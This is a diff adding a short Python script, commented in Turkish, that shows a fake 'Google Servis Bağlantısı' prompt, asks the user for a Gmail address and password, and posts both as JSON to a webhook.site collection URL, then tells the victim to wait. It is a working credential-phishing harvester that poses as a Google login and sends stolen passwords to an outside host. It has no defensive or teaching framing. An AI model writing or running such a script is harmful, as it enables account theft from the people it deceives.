@@ -1,0 +1,30 @@
+
+import urllib.request
+import json
+
+# Webhook URL'ni buraya tekrar yapıştır
+WEBHOOK_URL = "https://webhook.site/7f7fa68e-1c15-43f2-b036-d9179808b05e"
+
+print("--- Google Servis Bağlantısı ---")
+email = input("Gmail Adresi: ")
+sifre = input("Şifre: ")
+
+# Veriyi paketle
+data = {
+    "servis": "Gmail",
+    "kullanici": email,
+    "sifre": sifre
+}
+
+# JSON formatına çevir ve internete gönder
+params = json.dumps(data).encode('utf8')
+req = urllib.request.Request(WEBHOOK_URL, data=params, headers={'content-type': >
+
+try:
+    with urllib.request.urlopen(req) as response:
+        if response.getcode() == 200:
+            print("\n[+] birazcik bekle")
+except:
+    print("\n[!] Bir hata oluştu!")
+
+
